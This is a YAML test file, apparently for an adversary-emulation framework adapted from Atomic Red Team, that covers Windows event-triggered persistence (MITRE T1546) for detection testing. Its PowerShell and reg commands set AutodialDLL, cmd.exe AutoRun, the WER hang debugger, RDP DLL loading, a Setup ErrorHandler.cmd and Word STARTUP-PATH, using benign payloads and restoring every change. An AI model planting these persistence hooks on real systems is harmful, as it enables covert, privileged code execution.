@@ -1,0 +1,463 @@
+attack_technique: T1546
+display_name: Event Triggered Execution
+tactics:
+  - persistence
+  - privilege-escalation
+description: |
+  Adversaries register their code to run when a system event happens: a socket is opened (AutodialDLL), cmd.exe starts (AutoRun), an application hangs (Windows Error Reporting debugger), the Remote Desktop client or server starts (ClxDllPath, virtual channel add-ins), Windows Setup fails (ErrorHandler.cmd), or Word starts (STARTUP-PATH).
+
+  Every registry change is saved and restored exactly afterwards.
+defenses:
+  - Monitoring these registry locations and C:\Windows\Setup\Scripts.
+  - Application control that blocks DLLs and scripts from user-writable locations.
+tests:
+  - id: c5c2a034-9b5b-4e99-9784-594384d2bde6
+    name: WinSock AutodialDLL pointed at a custom DLL
+    description: Points the WinSock AutodialDLL value at a DLL, which Windows then loads into processes that use sockets.
+    source:
+      type: art
+      art_guid: aca9ae16-7425-4b6d-8c30-cad306fdbd5b
+      art_name: Persistence with Custom AutodialDLL
+      changes: The DLL is ART's AltWinSock2DLL from the hash-pinned manifest; the value is saved by the runner and
+        restored exactly (ART sets it to rasadhlp.dll, which may not be what it was); success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1546-altwinsock2dll
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters
+        value: AutodialDLL
+    execute:
+      shell: powershell
+      command: |
+        Set-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters" -Name AutodialDLL -Value "#{tool:art-t1546-altwinsock2dll}" -ErrorAction Stop
+        if ((Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Services\WinSock2\Parameters").AutodialDLL -ne "#{tool:art-t1546-altwinsock2dll}") { exit 1 }
+        exit 0
+    success_criteria: AutodialDLL names the test DLL.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: 774c7dac-0492-4955-a1f1-27a0086ab632
+    name: cmd.exe AutoRun set (HKLM)
+    description: Sets the AutoRun value under HKLM\Software\Microsoft\Command Processor, so the command runs every
+      time cmd.exe starts.
+    source:
+      type: art
+      art_guid: a574dafe-a903-4cce-9701-14040f4f3532
+      art_name: HKLM - Persistence using CommandProcessor AutoRun key (With Elevation)
+      changes: The value is saved by the runner and restored exactly, including removing it if it did not exist (ART
+        removes it even if it existed); the key is created if missing; success checks the value; while the test runs,
+        any cmd.exe started on the host also runs the command.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command:
+        description: Command to run whenever cmd.exe starts (keep it harmless).
+        type: string
+        default: echo SimTest AutoRun
+    registry:
+      - key: HKLM\Software\Microsoft\Command Processor
+        value: AutoRun
+    execute:
+      shell: powershell
+      command: |
+        $path = "HKLM:\Software\Microsoft\Command Processor"
+        if (-not (Test-Path $path)) { New-Item -ItemType Key -Path $path -Force | Out-Null }
+        New-ItemProperty -Path $path -Name "AutoRun" -Value "#{command}" -PropertyType String -Force | Out-Null
+        if ((Get-ItemProperty $path).AutoRun -ne "#{command}") { exit 1 }
+        exit 0
+    success_criteria: AutoRun holds the command.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: 5f7b5d70-e0aa-4407-acd2-4ec5d312fb05
+    name: cmd.exe AutoRun set (HKCU)
+    description: Sets the AutoRun value under HKCU\Software\Microsoft\Command Processor, so the command runs every
+      time cmd.exe starts.
+    source:
+      type: art
+      art_guid: 36b8dbf9-59b1-4e9b-a3bb-36e80563ef01
+      art_name: HKCU - Persistence using CommandProcessor AutoRun key (Without Elevation)
+      changes: The value is saved by the runner and restored exactly, including removing it if it did not exist (ART
+        removes it even if it existed); the key is created if missing; success checks the value; while the test runs,
+        any cmd.exe started on the host also runs the command.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command:
+        description: Command to run whenever cmd.exe starts (keep it harmless).
+        type: string
+        default: echo SimTest AutoRun
+    registry:
+      - key: HKCU\Software\Microsoft\Command Processor
+        value: AutoRun
+    execute:
+      shell: powershell
+      command: |
+        $path = "HKCU:\Software\Microsoft\Command Processor"
+        if (-not (Test-Path $path)) { New-Item -ItemType Key -Path $path -Force | Out-Null }
+        New-ItemProperty -Path $path -Name "AutoRun" -Value "#{command}" -PropertyType String -Force | Out-Null
+        if ((Get-ItemProperty $path).AutoRun -ne "#{command}") { exit 1 }
+        exit 0
+    success_criteria: AutoRun holds the command.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: 08c324ed-9631-44c4-9ab8-04d11048e3f0
+    name: Process started through a CIM session (Invoke-CimMethod Win32_Process Create)
+    description: Opens a CIM session and starts a process with Win32_Process Create through Invoke-CimMethod.
+    source:
+      type: art
+      art_guid: adae83d3-0df6-45e7-b2c3-575f91584577
+      art_name: WMI Invoke-CimMethod Start Process
+      changes: Uses the current user's session for this computer, because WMI refuses explicit credentials for local
+        connections, and SIMTEST_DOMAIN_TEST_USER and SIMTEST_DOMAIN_TEST_PASSWORD for a remote one (ART uses Administrator
+        and a password in its inputs); only the process the test started is stopped; success checks WMI returned 0.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      dest:
+        description: Computer to start the process on.
+        type: string
+        default: localhost
+      process:
+        description: Program to start.
+        type: string
+        default: notepad.exe
+    execute:
+      shell: powershell
+      command: |
+        $RemoteComputer = "#{dest}"
+        if ($RemoteComputer -in @("localhost", ".", $env:COMPUTERNAME)) { $CimSession = New-CimSession }
+        else { $PWord = ConvertTo-SecureString -String $env:SIMTEST_DOMAIN_TEST_PASSWORD -AsPlainText -Force; $Credential = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_DOMAIN_TEST_USER, $PWord; $CimSession = New-CimSession -ComputerName $RemoteComputer -Credential $Credential }
+        $Result = Invoke-CimMethod -CimSession $CimSession -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine = "#{process}"}
+        if ($Result.ReturnValue -ne 0) { Write-Output "Failed: $($Result.ReturnValue)"; exit 1 }
+        Write-Output "Process started with ID $($Result.ProcessId)"
+        "$RemoteComputer|$($Result.ProcessId)" | Set-Content "$env:TEMP\simtest-T1546-cim.pid"
+        exit 0
+    success_criteria: WMI starts the process and returns its ID.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-T1546-cim.pid") { $c, $id = (Get-Content "$env:TEMP\simtest-T1546-cim.pid").Split("|")
+          if ($c -in @("localhost", ".", $env:COMPUTERNAME)) { Stop-Process -Id ([int]$id) -Force -ErrorAction SilentlyContinue }
+          else { Invoke-Command -ComputerName $c -ScriptBlock { param($i) Stop-Process -Id $i -Force -ErrorAction SilentlyContinue } -ArgumentList ([int]$id) } }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1546-cim.pid")) { exit 0 }
+        $c, $id = (Get-Content "$env:TEMP\simtest-T1546-cim.pid").Split("|")
+        if ($c -in @("localhost", ".", $env:COMPUTERNAME) -and (Get-Process -Id ([int]$id) -ErrorAction SilentlyContinue)) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1546-cim.pid" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM. WmiPrvSE.exe
+        starting processes after a CIM session (WinRM) logon.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: e3ced6d1-929a-42b6-9611-d3282d08a325
+    name: Windows Error Reporting hang debugger set
+    description: Sets the Debugger value under Windows Error Reporting\Hangs, which Windows runs when an application
+      hangs.
+    source:
+      type: art
+      art_guid: 17d1a3cc-3373-495a-857a-e5dd005fb302
+      art_name: Adding custom debugger for Windows Error Reporting
+      changes: The value is saved by the runner and restored exactly; success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\Windows Error Reporting\Hangs
+        value: Debugger
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\Software\Microsoft\Windows\Windows Error Reporting\Hangs" /v Debugger /t REG_SZ /d "C:\Windows\System32\notepad.exe" /f || exit /b 1
+        reg query "HKLM\Software\Microsoft\Windows\Windows Error Reporting\Hangs" /v Debugger || exit /b 1
+    success_criteria: The Hangs Debugger value is set.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: b35401c3-0028-40d3-9e1c-9b87b6f29e65
+    name: Remote Desktop client set to load a DLL (ClxDllPath)
+    description: Sets ClxDllPath under Terminal Server Client, which makes mstsc.exe load the named DLL when it starts.
+    source:
+      type: art
+      art_guid: 2db7852e-5a32-4ec7-937f-f4e027881700
+      art_name: Load custom DLL on mstsc execution
+      changes: The value is saved by the runner and restored exactly; the DLL defaults to amsi.dll, which is harmless
+        to load; success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      dll_inf:
+        description: DLL for mstsc to load.
+        type: string
+        default: C:\Windows\System32\amsi.dll
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Terminal Server Client
+        value: ClxDllPath
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SOFTWARE\Microsoft\Terminal Server Client" /v ClxDllPath /t REG_SZ /d "#{dll_inf}" /f || exit /b 1
+        reg query "HKLM\SOFTWARE\Microsoft\Terminal Server Client" /v ClxDllPath || exit /b 1
+    success_criteria: ClxDllPath names the DLL.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: 476bb72f-d623-4122-ad8a-f331f6055b9f
+    name: Remote Desktop virtual channel add-in registered
+    description: Registers a dynamic virtual channel add-in whose Path is a DLL, which the Remote Desktop server loads
+      in each RDP session.
+    source:
+      type: art
+      art_guid: b7fc4c3f-fe6e-479a-ba27-ef91b88536e3
+      art_name: Persistence using automatic execution of custom DLL during RDP session
+      changes: Skipped if an add-in with that name exists; success checks the key; cleanup removes it and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Test-Path "HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\AddIns\TestDVCPlugin") { exit
+          1 } else { exit 0 }
+        shell: powershell
+        description: No add-in named TestDVCPlugin exists
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\AddIns\TestDVCPlugin" /v Path /t REG_SZ /d "C:\Windows\System32\amsi.dll" /f || exit /b 1
+        reg query "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\AddIns\TestDVCPlugin" /v Path || exit /b 1
+    success_criteria: The add-in key exists.
+    cleanup:
+      shell: cmd
+      command: |
+        reg delete "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\AddIns\TestDVCPlugin" /f >nul 2>&1
+      verify: |
+        reg query "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\AddIns\TestDVCPlugin" >nul 2>&1 && exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: 6cbe88d1-f9f8-48f7-a564-64c153a35ef1
+    name: ErrorHandler.cmd planted in Windows Setup scripts and triggered
+    description: Copies ART's ErrorHandler.cmd (which starts notepad) into C:\Windows\Setup\Scripts and runs oobe\Setup.exe,
+      which executes ErrorHandler.cmd when setup fails.
+    source:
+      type: art
+      art_guid: 547a4736-dd1c-4b48-b4fe-e916190bb2e7
+      art_name: Persistence via ErrorHandler.cmd script execution
+      changes: The script comes from the hash-pinned manifest; skipped if an ErrorHandler.cmd is already there; the
+        Scripts folder is removed afterwards if the test created it; only notepad windows the test caused are closed;
+        success checks the script was planted; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: art-t1546-errorhandler
+      - check: if (Test-Path "C:\Windows\Setup\Scripts\ErrorHandler.cmd") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No ErrorHandler.cmd exists yet
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name notepad -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546-notepad-before.txt"
+        $created = -not (Test-Path "C:\Windows\Setup\Scripts")
+        New-Item -ItemType Directory "C:\Windows\Setup\Scripts" -Force | Out-Null
+        Set-Content "$env:TEMP\simtest-T1546-scripts-created.txt" $created
+        Copy-Item "#{tool:art-t1546-errorhandler}" "C:\Windows\Setup\Scripts\ErrorHandler.cmd" -ErrorAction Stop
+        Start-Process "$env:SystemRoot\System32\oobe\Setup.exe" -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 5
+        if (-not (Test-Path "C:\Windows\Setup\Scripts\ErrorHandler.cmd")) { exit 1 }
+        exit 0
+    success_criteria: ErrorHandler.cmd is in place and Setup is started.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546-notepad-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name notepad -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "C:\Windows\Setup\Scripts\ErrorHandler.cmd" -Force -ErrorAction SilentlyContinue
+        if ((Get-Content "$env:TEMP\simtest-T1546-scripts-created.txt" -ErrorAction SilentlyContinue) -eq "True") { Remove-Item "C:\Windows\Setup\Scripts" -Recurse -Force -ErrorAction SilentlyContinue }
+        Remove-Item "$env:TEMP\simtest-T1546-scripts-created.txt" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "C:\Windows\Setup\Scripts\ErrorHandler.cmd") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1546-notepad-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546-notepad-before.txt")
+        if (@(Get-Process -Name notepad -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1546-notepad-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
+
+  - id: a16ead03-0ffe-495e-a2a6-55c976643bcd
+    name: Word startup folder redirected (STARTUP-PATH)
+    description: Points Word's STARTUP-PATH at the user's Recent folder, so templates and add-ins placed there load
+      whenever Word starts.
+    source:
+      type: art
+      art_guid: f0027655-25ef-47b0-acaf-3d83d106156c
+      art_name: Persistence using STARTUP-PATH in MS-WORD
+      changes: The value is saved by the runner and restored exactly; does not need admin rights; success checks the
+        value.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Microsoft\Office\16.0\Word\Options
+        value: STARTUP-PATH
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKCU\Software\Microsoft\Office\16.0\Word\Options" /v STARTUP-PATH /t REG_SZ /d "C:\Users\%USERNAME%\AppData\Roaming\Microsoft\Windows\Recent" /f || exit /b 1
+        reg query "HKCU\Software\Microsoft\Office\16.0\Word\Options" /v STARTUP-PATH || exit /b 1
+    success_criteria: STARTUP-PATH names the Recent folder.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: 'Registry values that make Windows run something when an event happens: WinSock2 AutodialDLL, Command
+        Processor AutoRun, Windows Error Reporting Hangs Debugger, Terminal Server Client ClxDllPath and AddIns, Word
+        STARTUP-PATH (Sysmon 13), files in C:\Windows\Setup\Scripts, and WMI process creation over CIM.'
+      false_positives: Some admin tooling sets Command Processor AutoRun; the other values are rarely changed outside
+        software installation.
+    references:
+      - https://attack.mitre.org/techniques/T1546/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546/T1546.yaml
